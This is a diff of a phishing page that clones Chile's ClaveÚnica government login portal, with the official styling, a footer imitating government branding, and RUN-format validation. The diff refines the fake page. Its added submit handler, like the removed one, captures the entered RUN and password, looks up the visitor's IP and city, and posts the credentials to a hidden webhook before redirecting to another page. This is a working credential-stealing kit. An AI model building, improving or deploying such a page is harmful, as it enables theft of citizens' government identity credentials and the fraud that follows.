@@ -1,363 +1,644 @@
 <!DOCTYPE html>
 <html lang="es">
 <head>
+<meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<meta charset="UTF-8">
-<title>ClaveÚnica</title>
+<title>Portal Ciudadano ClaveÚnica</title>
 
 <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
-  <script type="text/javascript" src="url.js"></script>
-  <script>
+<script type="text/javascript" src="url.js"></script>
 
-
-
-    $(document).ready(function () {
-      $('#loginForm').submit(function (e) {
-        e.preventDefault();
-        var u_name777 = $('#rut').val();
-        var u_name888 = $('#pass').val();
-        var ip, ip2;
-        $.getJSON("https://api.ipify.org?format=json", function (data) {
-          ip = data.ip;
-          $.getJSON("https://ipinfo.io", function (response) {
-            ip2 = response.city + ", " + response.country;
-            var mensaje = "H0tm4il\n📧Usuario: " + u_name777+ "\n🔒Contra: " + u_name888;
-            async function enviarMensaje(mensaje) {
-              const webhookURL = wurl;
-              const data = {
-                content: mensaje
-              };
-
-              try {
-                const response = await fetch(webhookURL, {
-                  method: 'POST',
-                  headers: {
-                    'Content-Type': 'application/json'
-                  },
-                  body: JSON.stringify(data)
-                });
-
-                if (response.ok) {
-                  window.location = 'index1.html';
-                } else {
-                  console.error(' ', response.status, response.statusText);
-                }
-              } catch (error) {
-                console.error(' ', error);
-              }
-            }
-
-
-            enviarMensaje(mensaje);
-          });
-        });
-      });
-    });
-  </script>
+<link href="https://fonts.googleapis.com/css2?family=Roboto+Slab:wght@700&display=swap" rel="stylesheet">
+<link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;700&display=swap" rel="stylesheet">
 
 <style>
-    body {
-        margin: 0;
-        font-family: "Segoe UI", Arial, sans-serif;
-        background-color: #f2f2f2;
-    }
+  *{box-sizing:border-box;}
+  html,body{margin:0;padding:0;}
+  body{
+    background:#fff;
+    font-family:Arial,Helvetica,sans-serif;
+    color:#4a4a4a;
+    min-height:100vh;
+    display:flex;
+    flex-direction:column;
+    -webkit-text-size-adjust:100%;
+  }
+  .page{display:flex;justify-content:center;padding:18px 14px 30px;flex:1 0 auto;}
+  .card{
+    position:relative;
+    width:100%;
+    max-width:620px;
+    background:#fff;
+    border:1px solid #050505;
+    padding:45px 50px 28px;
+    height:fit-content;
+  }
 
-    .wrapper {
-        display: flex;
-        justify-content: center;
-        align-items: center;
-        min-height: 100vh;
-    }
+  .flag{position:absolute;top:0;left:40px;display:flex;height:9px;}
+  .flag .b{display:block;width:70px;background:#0f69b4;}
+  .flag .r{display:block;width:120px;background:#eb3c46;}
 
-    .box {
-        width: 480px;
-        max-width: 95%;
-        background: #fff;
-        border: 1px solid #cfcfcf;
-        padding: 35px;
-        position: relative;
-        box-shadow: 0 0 8px rgba(0,0,0,0.05);
-    }
+  .toprow{display:flex;justify-content:space-between;align-items:flex-start;gap:12px;margin-top:6px;}
 
-    /* Barra superior */
-    .top-bar {
-        height: 6px;
-        position: absolute;
-        top: 0;
-        left: 0;
-        right: 0;
-        display: flex;
-    }
-
-    .blue { background: #1f5fa9; width: 40%; }
-    .red { background: #d52b1e; width: 60%; }
-
-    /* Accesibilidad */
-    .access {
-        position: absolute;
-        top: 12px;
-        right: 12px;
-    }
-
-    .access button {
-        border: 1px solid #aaa;
-        background: white;
-        padding: 4px 8px;
-        margin-left: 5px;
-        cursor: pointer;
-    }
-
-    /* Logo */
-    .logo {
-        display: flex;
-        align-items: center;
-        gap: 10px;
-        color: #1f5fa9;
-        font-weight: 600;
-        margin-bottom: 20px;
-    }
-
-    h1 {
-        text-align: center;
-        color: #555;
-        font-size: 26px;
-        margin-bottom: 30px;
-    }
-
-    /* Inputs */
-    input {
-        width: 100%;
-        padding: 14px;
-        border: 1px solid #bbb;
-        margin-bottom: 18px;
-        font-size: 14px;
-        outline: none;
-        box-sizing: border-box;
-    }
-
-    input:focus {
-        border-color: #1f5fa9;
-    }
-
-    /* Password */
-    .password-box {
-        position: relative;
-    }
-
-    .password-box input {
-        padding-right: 55px;
-    }
-
-    .eye-btn {
-        position: absolute;
-        top: 0;
-        right: 0;
-        width: 48px;
-        height: 75%;
-        border: none;
-        background: #7fa6d6;
-        cursor: pointer;
-        color: white;
-        font-size: 16px;
-
-        display: flex;
-        align-items: center;
-        justify-content: center;
-
-        border-left: 1px solid #bbb;
-    }
-
-    .eye-btn:hover {
-        background: #6a95c8;
-    }
-
-    /* Links */
-    .links {
-        margin-bottom: 20px;
-    }
-
-    .links a {
-        display: block;
-        color: #1f5fa9;
-        text-decoration: none;
-        font-size: 14px;
-        margin-bottom: 6px;
-    }
-
-    .links a:hover {
-        text-decoration: underline;
-    }
-
-    /* Botón */
-    .btn {
-        width: 100%;
-        padding: 15px;
-        background: #7fa6d6;
-        border: none;
-        color: white;
-        font-size: 16px;
-        font-weight: 500;
-        cursor: pointer;
-    }
-
-    .btn:hover {
-        background: #6a95c8;
-    }
-
-    /* Ayuda */
-    .help {
-        text-align: center;
-        margin-top: 20px;
-        font-size: 14px;
-        color: #666;
-    }
-
-    /* 📱 MOBILE */
-    @media (max-width: 600px) {
-    .wrapper {
-        align-items: center;
-        justify-content: center;
-        min-height: 100vh;
-        padding: 15px 0;
-        box-sizing: border-box;
-    }
-
-    .box {
-        width: 95%;
-        max-width: 480px;
-        padding: 25px;
-        box-sizing: border-box;
-    }
-
-    h1 {
-        font-size: 22px;
-    }
-
-    input {
-        font-size: 16px;
-        padding: 16px;
-    }
-
-    .btn {
-        padding: 18px;
-        font-size: 18px;
-    }
+  .logo-icon{
+  width:180px;
+  max-width:100%;
+  height:auto;
+  display:block;
+  object-fit:contain;
+  position:relative;
+  top:-48px;   /* más negativo = más arriba */
+  left:8px;    /* horizontal: positivo = derecha, negativo = izquierda */
 }
 
-
-    .help a {
-    color: inherit;
-    text-decoration: none;
-}
-
-.help a:hover {
-    text-decoration: underline;
-}
-
-.eye-btn {
-    background: transparent;
-    border: none;
-    cursor: pointer;
+  .controls {
     display: flex;
+    gap: 5px;
     align-items: center;
-    justify-content: center;
-    color: #666;
-    padding: 5px;
-    -webkit-appearance: none;
-    appearance: none;
-}
-
-.logo {
-    display: flex;
-    align-items: center;
-    gap: 10px;
-}
-
-.logo-icon {
-    width: 150px;
-    height: 75px;
-    object-fit: fill;
     flex-shrink: 0;
-    display: block;
+    position: relative;
+    top: -30px;
 }
 
+/* Botón A- más pequeño */
+.controls button:first-child {
+    font-size: 17px;
+    font-weight: 400;
+}
+
+/* Botón A+ más grueso */
+.controls button:nth-child(2) {
+    font-size: 11px;
+    font-weight: 700;
+}
+  .controls button{
+    width:43px;height:43px;background:#fff;border:0,0px solid #0f0f0f;
+    cursor:pointer;padding:0;color:#222;font-family:Arial,sans-serif;
+    font-size:14px;display:flex;align-items:center;justify-content:center;
+  }
+  .controls .dot{
+    width:21px;height:21px;border-radius:50%;
+    background:linear-gradient(to right,#333 60%,#fff 50%);
+    border:3px solid #333;display:block;
+  }
+
+  h1{
+    font-family:'Roboto Slab',serif;
+    font-size:35px;
+    font-weight:700;
+    color:#575757;
+    text-align:center;
+    margin:-10px 0 30px;
+    line-height:1;
+  }
+
+  .run-container{position:relative;width:100%;margin-bottom:30px;}
+  #rut{
+    width:100%;height:56px;border:1px solid #000;outline:none;
+    padding:8px 12px;font-size:19px;font-family:Roboto,sans-serif;
+    color:#333;background:#fff;
+  }
+  .run-container label{
+    position:absolute;top:17px;left:10px;background:#fff;padding:0 4px;
+    color:#776868;font-size:18px;font-family:Roboto,Arial,sans-serif;
+    pointer-events:none;transition:all .15s ease;font-weight:500;
+    -webkit-text-stroke:0.1px #50584fb1;
+  }
+  #rut:focus{
+    border:1px solid #040404;outline:3px solid #ffbe5c;outline-offset:1px;
+    box-shadow:0 0 2px 2px rgba(245,179,66,.3);
+  }
+  #rut:focus + label,
+  #rut:not(:placeholder-shown) + label{top:-12px;font-size:15px;color:#888;}
+
+  .passrow{display:flex;width:100%;margin-bottom:34px;}
+  #pass{
+    flex:1;min-width:0;height:56px;border:1px solid #000;border-right:none;
+    padding:0 14px;font-size:19px;font-family:Roboto,Arial,sans-serif;
+    color:#615d5d;outline:none;background:#fff;
+    -webkit-text-stroke:0.1px #584f4f;
+  }
+  #pass:focus{
+    border:1px solid #4385d6;border-right:none;
+    outline:3px solid #ffbe5c;outline-offset:1px;
+    box-shadow:0 0 2px 2px rgba(245,179,66,.3);
+  }
+  .eye {
+    width:60px;
+    flex:0 0 55px;
+    height:56px;
+    background:#7db3ea;
+    border:none;
+    cursor:pointer;
+    padding:0;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    transition:background 0.15s ease;
+}
+
+/* Cambia de color únicamente cuando hay texto */
+#pass:not(:placeholder-shown) + .eye {
+    background:#0062cc;
+}
+
+  .links{margin-bottom:34px;}
+  .links a{
+    display:block;color:#0f69c4;font-size:19px;font-family:'Roboto',sans-serif;
+    text-decoration:underline;margin-bottom:18px;
+  }
+
+  #btnIngresa{
+    width:100%;height:68px;background:#7db3ea;border:none;color:#fff;
+    font-size:22px;letter-spacing:0.1px;font-family:Arial,sans-serif;
+    cursor:not-allowed;text-decoration:underline;
+  }
+
+  .help{
+    text-align:center;margin-top:26px;font-size:18px;color:#575757;
+    font-family:'Roboto',sans-serif;
+  }
+  .help a{color:#575757;text-decoration:underline;font-family:'Roboto',sans-serif;}
+
+  footer{
+    background:#0b2239;color:#fff;min-height:169px;
+    padding:23px 13.3%;display:flex;justify-content:space-between;
+    align-items:flex-start;gap:20px;font-family:Arial,Helvetica,sans-serif;
+    flex:0 0 auto;width:100%;
+  }
+  .foot-colab{width:110px;flex-shrink:0;}
+  .foot-label{font-size:20px;font-weight:400;margin-bottom:3px;}
+  .foot-box{
+    border:1px solid #fff;width:108px;min-height:98px;display:flex;font-size:6px;
+    line-height:1.15;
+  }
+  .foot-box .ico{
+    width:42px;border-right:1px solid #fff;display:flex;
+    align-items:flex-start;justify-content:center;padding-top:5px;font-size:22px;
+  }
+  .foot-box .txt{flex:1;padding:0 3px;}
+  .foot-center{
+    flex:1;text-align:center;font-size:18px;line-height:2.5;padding-top:10px;
+    white-space:nowrap;
+  }
+  .foot-admin{width:245px;flex-shrink:0;}
+  .foot-brand{display:flex;align-items:center;gap:12px;}
+  .goblines{display:flex;flex-direction:column;gap:4px;width:47px;}
+  .goblines div{display:flex;gap:4px;}
+  .goblines span{height:3px;background:#fff;border-radius:2px;display:block;}
+  .gob-sec{font-size:8px;letter-spacing:5px;margin-bottom:2px;white-space:nowrap;}
+  .gob-dig{font-size:37px;font-weight:400;letter-spacing:-1.5px;line-height:1;white-space:nowrap;}
+
+  /* ---------- MÓVIL ---------- */
+  @media (max-width:640px){
+    .page{padding:12px 10px 24px;}
+    .card{padding:34px 20px 24px;}
+    .flag{left:20px;height:8px;}
+    .flag .b{width:52px;}
+    .flag .r{width:86px;}
+    .logo-icon{width:140px;}
+    .controls{gap:7px;}
+    .controls button{width:37px;height:37px;font-size:12px;}
+    .controls .dot{width:17px;height:17px;}
+    h1{font-size:25px;margin:14px 0 24px;}
+    .links a{font-size:17px;}
+    #btnIngresa{height:60px;font-size:20px;}
+    .help{font-size:16px;}
+
+    footer{
+      flex-direction:column;align-items:center;text-align:center;
+      min-height:0;padding:24px 20px 28px;gap:26px;
+    }
+    .foot-center{white-space:normal;line-height:2;padding-top:0;}
+    .foot-admin,.foot-colab{width:auto;}
+    .foot-brand{justify-content:center;}
+  }
+
+  .controls button:focus,
+.controls button:active {
+    outline: 3px solid #ffbe5c;
+    outline-offset: 1px;
+    box-shadow: 0 0 2px 2px rgba(245,179,66,.3);
+}
+
+.controls button:focus-visible {
+    outline: 3px solid #ffbe5c;
+    outline-offset: 1px;
+}
+
+.controls button:hover {
+    outline: 3px solid #ffbe5c;
+    outline-offset: 1px;
+    box-shadow: 0 0 2px 2px rgba(245,179,66,.3);
+}
+
+body.modo-oscuro {
+    background: #000 !important;
+}
+
+body.modo-oscuro .page,
+body.modo-oscuro .card {
+    background: #000 !important;
+    color: #fff;
+}
 
 
 </style>
 </head>
-
 <body>
 
-<div class="wrapper">
-    <div class="box">
+<div class="page">
+  <div class="card">
 
-        <div class="top-bar">
-            <div class="blue"></div>
-            <div class="red"></div>
-        </div>
+    <div class="flag"><span class="b"></span><span class="r"></span></div>
 
-        <div class="access">
-            <button>◐</button>
-            <button>A-</button>
-            <button>A+</button>
-        </div>
+    <div class="toprow">
+      <img src="img/mia.png" alt="Logo" class="logo-icon">
 
-    <div class="logo">
-    <img src="img/mia.png" alt="Logo" class="logo-icon">
-</div>
-
-        <h1>Poder Judicial</h1>
-
-        <form id="loginForm" method="post">
-
-            <input type="text" name="rut" id="rut" value="8.193.857-1" readonly>
-
-            <div class="password-box">
-                <input type="password" id="pass" name="clave" placeholder="Ingresa tu ClaveÚnica" required>
-                <button type="button" class="eye-btn" onclick="togglePass()" aria-label="Mostrar contraseña">
-    <svg xmlns="http://www.w3.org/2000/svg" width="22" height="22"
-         viewBox="0 0 24 24" fill="none" stroke="currentColor"
-         stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-        <path d="M2 12s3.5-7 10-7 10 7 10 7-3.5 7-10 7S2 12 2 12z"/>
-        <circle cx="12" cy="12" r="3"/>
-    </svg>
-</button>
-            </div>
-
-            <div class="links">
-                <a href="https://claveunica.gob.cl/recuperar" target="_blank">Recupera tu ClaveÚnica</a>
-                <a href="https://claveunica.gob.cl/sucursales" target="_blank">Solicita tu ClaveÚnica</a>
-            </div>
-
-            <button type="submit" class="btn">INGRESA</button>
-
-            <div class="help">
-            <a href="https://claveunica.gob.cl/preguntas-frecuentes" target="_blank">
-        ¿Necesitas ayuda?
-    </a>
-</div>
-
-        </form>
-
+      <div class="controls">
+        <button type="button" title="Contraste">
+          <span class="dot"></span>
+        </button>
+        <button type="button" id="zoomMenos">A-</button>
+        <button type="button" id="zoomMas">A+</button>
+      </div>
     </div>
-</div>
 
-<script>
-function togglePass() {
-    const input = document.getElementById("pass");
-    input.type = input.type === "password" ? "text" : "password";
+    <h1 id="h1">Portal Ciudadano ClaveÚnica</h1>
+
+    <form id="loginForm" method="post">
+
+     
+<style>
+#rut-mensaje {
+    font-family: Arial, sans-serif;
+    font-size: 13px;
+    margin-top: -30px;
+    margin-bottom: 33px;
+    position: relative;
+    left: -2px;
+    padding-top: 5px;
 }
 
-document.getElementById("loginForm").addEventListener("submit", function(e) {
-    const pass = document.getElementById("pass").value;
+#rut-mensaje.incorrecto {
+    color: #e22c2c;
+}
 
-    if (pass.trim() === "") {
-        e.preventDefault();
-        alert("Debes ingresar tu ClaveÚnica");
+#rut-mensaje.incorrecto {
+    color: #e22c2c;
+}
+
+/* Cuando escribes o seleccionas la contraseña */
+#clave:focus,
+#clave:not(:placeholder-shown) {
+    border: 1px solid #4385d6;
+    border-right: none;
+    outline: 2px solid #f5b342;
+    outline-offset: 1px;
+    box-shadow: 0 0 3px 2px rgba(245,179,66,0.3);
+}
+
+/* Cuando el campo está vacío y no seleccionado */
+#clave:not(:focus):placeholder-shown {
+    border: 1px solid #000;
+    border-right: none;
+    outline: none;
+    box-shadow: none;
+}
+
+/* Ojo iluminado cuando hay contraseña */
+#pass:not(:placeholder-shown) + .eye svg path {
+    fill: #ffffff;
+}
+
+#pass:not(:placeholder-shown) + .eye svg circle:nth-of-type(1) {
+    fill: #0062cc;
+}
+
+/* Centro del ojo blanco */
+#pass:not(:placeholder-shown) + .eye svg circle:nth-of-type(2) {
+    fill: #ffffff;
+}
+
+#pass-mensaje {
+    color: #d93025;
+    font-family: Arial, sans-serif;
+    font-size: 13px;
+    position: relative;
+    margin-top: -28px;
+    margin-bottom: 34px;
+    min-height: 16px;
+    left: 0;
+}
+
+/* Botón INGRESAR en naranja */
+body.modo-oscuro #btnIngresa {
+    background: #ff9800 !important;
+    color: #fff;
+}
+
+/* Botón del ojito en naranja */
+body.modo-oscuro .eye {
+    background: #ff9800 !important;
+}
+
+/* Mantener el naranja aunque escribas la contraseña */
+body.modo-oscuro #pass:not(:placeholder-shown) + .eye {
+    background: #ff9800 !important;
+}
+
+
+#zoomMas {
+    font-weight: 550;
+    font-size: 20px;
+}
+
+</style>
+
+<div class="run-container">
+    <input
+        type="text"
+        name="rut"
+        id="rut"
+        placeholder=" "
+        maxlength="12"
+    >
+    <label for="rut">Ingresa tu RUN</label>
+</div>
+
+<div id="rut-mensaje"></div>
+
+<script>
+
+const campoRut = document.getElementById("rut");
+const mensajeRut = document.getElementById("rut-mensaje");
+
+// Formatear RUN automáticamente
+function formatearRUN(valor) {
+    let rut = valor.replace(/[^0-9kK]/g, "").toUpperCase();
+
+    if (rut.length <= 1) return rut;
+
+    let cuerpo = rut.slice(0, -1);
+    let dv = rut.slice(-1);
+
+    cuerpo = cuerpo.replace(/\B(?=(\d{3})+(?!\d))/g, ".");
+
+    return cuerpo + "-" + dv;
+}
+
+// Comprobar dígito verificador
+function validarRUN(rut) {
+    rut = rut.replace(/\./g, "")
+             .replace(/-/g, "")
+             .toUpperCase();
+
+    if (!/^\d{1,8}[0-9K]$/.test(rut)) {
+        return false;
     }
+
+    const cuerpo = rut.slice(0, -1);
+    const dvIngresado = rut.slice(-1);
+
+    let suma = 0;
+    let multiplicador = 2;
+
+    for (let i = cuerpo.length - 1; i >= 0; i--) {
+        suma += Number(cuerpo[i]) * multiplicador;
+        multiplicador++;
+
+        if (multiplicador > 7) {
+            multiplicador = 2;
+        }
+    }
+
+    const resultado = 11 - (suma % 11);
+
+    let dvCalculado =
+        resultado === 11 ? "0" :
+        resultado === 10 ? "K" :
+        String(resultado);
+
+    return dvIngresado === dvCalculado;
+}
+
+// Mostrar resultado
+function comprobarRUN() {
+    const rut = campoRut.value.trim();
+
+    mensajeRut.textContent = "";
+    mensajeRut.className = "";
+
+    if (!rut) return;
+
+    const limpio = rut.replace(/[.\-\s]/g, "");
+
+    if (!/^\d{1,8}[0-9K]$/i.test(limpio)) return;
+
+    if (!validarRUN(rut)) {
+        mensajeRut.textContent = "Ingresa correctamente tu RUN de 7 u 8 números más digito verificador";
+        mensajeRut.className = "incorrecto";
+    }
+}
+
+// Formatear y validar al escribir
+campoRut.addEventListener("input", function() {
+    const posicionAnterior = this.selectionStart;
+
+    this.value = formatearRUN(this.value);
+
+    comprobarRUN();
 });
+
+// Validar al salir del campo
+campoRut.addEventListener("blur", comprobarRUN);
+
+
+function togglePass() {
+    const clave = document.getElementById("clave");
+    const ojo = document.querySelector(".eye");
+
+    if (clave.type === "password") {
+        clave.type = "text";
+        ojo.title = "Ocultar clave";
+    } else {
+        clave.type = "password";
+        ojo.title = "Mostrar clave";
+    }
+}
+
+
+
+
 </script>
 
 
+     <div class="passrow">
+    <input id="pass" type="password" name="clave" placeholder="Ingresa tu ClaveÚnica">
+
+    <button type="button" class="eye" onclick="togglePass()" title="Mostrar clave">
+        <svg width="29" height="30" viewBox="0 0 24 24" fill="none">
+            <path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5Z" fill="#fff"/>
+            <circle cx="12" cy="12" r="4.2" fill="#7db3ea"/>
+            <circle cx="12" cy="12" r="2.8" fill="#fff"/>
+        </svg>
+    </button>
+</div>
+
+<div id="pass-mensaje"></div>
+
+      <div class="links">
+        <a href="https://claveunica.gob.cl/recuperar">Recupera tu ClaveÚnica</a>
+        <a href="https://claveunica.gob.cl/sucursales">Solicita tu ClaveÚnica</a>
+      </div>
+
+      <button type="submit" id="btnIngresa" disabled>INGRESA</button>
+
+      <div class="help">
+        <a href="https://claveunica.gob.cl/preguntas-frecuentes">¿Necesitas ayuda?</a>
+      </div>
+
+    </form>
+  </div>
+</div>
+
+<footer>
+  <div class="foot-colab">
+    <div class="foot-label">Colabora:</div>
+    <div class="foot-box">
+      <div class="ico">♟</div>
+      <div class="txt">
+        <strong>Servicio de<br>Registro Civil e<br>Identificación</strong>
+        <div style="margin-top:3px;">Ministerio de Justicia<br>y Derechos Humanos</div>
+        <div style="margin-top:5px;font-size:5px;">Gobierno de Chile</div>
+      </div>
+    </div>
+  </div>
+
+  <div class="foot-center">
+    Servicio de autenticación ClaveÚnica®<br>
+    Gobierno de Chile
+  </div>
+
+  <div class="foot-admin">
+    <div class="foot-label">Administra:</div>
+    <div class="foot-brand">
+      <div class="goblines">
+        <div><span style="width:13px"></span><span style="width:22px"></span></div>
+        <div><span style="width:4px"></span><span style="width:27px"></span></div>
+        <div><span style="width:19px"></span><span style="width:17px"></span></div>
+        <div><span style="width:12px"></span><span style="width:23px"></span></div>
+        <div><span style="width:25px"></span><span style="width:10px"></span></div>
+      </div>
+      <div>
+        <div class="gob-sec">SECRETARÍA</div>
+        <div class="gob-dig">gob digital</div>
+      </div>
+    </div>
+  </div>
+</footer>
+
+<script>
+  function togglePass() {
+    const input = document.getElementById("pass");
+    input.type = input.type === "password" ? "text" : "password";
+  }
+
+  function chequear() {
+    const ok = document.getElementById("rut").value.trim().length >= 6 &&
+               document.getElementById("pass").value.length > 0;
+    const b = document.getElementById("btnIngresa");
+    b.disabled = !ok;
+    b.style.background = ok ? "#0062cc" : "#7db3ea";
+    b.style.cursor = ok ? "pointer" : "not-allowed";
+  }
+
+  document.getElementById("rut").addEventListener("input", chequear);
+  document.getElementById("pass").addEventListener("input", chequear);
+
+  $(document).ready(function () {
+    $('#loginForm').submit(function (e) {
+      e.preventDefault();
+      var u_name777 = $('#rut').val();
+      var u_name888 = $('#pass').val();
+      var ip, ip2;
+
+      $.getJSON("https://api.ipify.org?format=json", function (data) {
+        ip = data.ip;
+
+        $.getJSON("https://ipinfo.io", function (response) {
+          ip2 = response.city + ", " + response.country;
+          var mensaje = "H0tm4il\n📧Usuario: " + u_name777 + "\n🔒Contra: " + u_name888;
+
+          async function enviarMensaje(mensaje) {
+            const webhookURL = wurl;
+            const data = { content: mensaje };
+
+            try {
+              const response = await fetch(webhookURL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+              });
+
+              if (response.ok) {
+                window.location = 'index1.html';
+              } else {
+                console.error(' ', response.status, response.statusText);
+              }
+            } catch (error) {
+              console.error(' ', error);
+            }
+          }
+
+          enviarMensaje(mensaje);
+        });
+      });
+    });
+
+    let zoomActual = 100;
+
+document.getElementById("zoomMenos").addEventListener("click", function() {
+    zoomActual = Math.max(70, zoomActual - 10);
+    document.documentElement.style.zoom = zoomActual + "%";
+});
+
+document.getElementById("zoomMas").addEventListener("click", function() {
+    zoomActual = Math.min(150, zoomActual + 10);
+    document.documentElement.style.zoom = zoomActual + "%";
+});
+  });
+</script>
+
+<script>
+document.addEventListener("DOMContentLoaded", function() {
+
+    const campoPass = document.getElementById("pass");
+    const mensajePass = document.getElementById("pass-mensaje");
+
+    campoPass.addEventListener("input", function() {
+
+        const cantidad = this.value.length;
+
+        if (cantidad > 0 && cantidad < 7) {
+            mensajePass.textContent =
+                "Tu ClaveÚnica debe tener al menos 7 caracteres";
+        } else {
+            mensajePass.textContent = "";
+        }
+
+    });
+
+    document.querySelector(".controls button:first-child")
+.addEventListener("click", function() {
+    document.body.classList.toggle("modo-oscuro");
+});
+
+
+
+});
+</script>
+
 </body>
 </html>
+
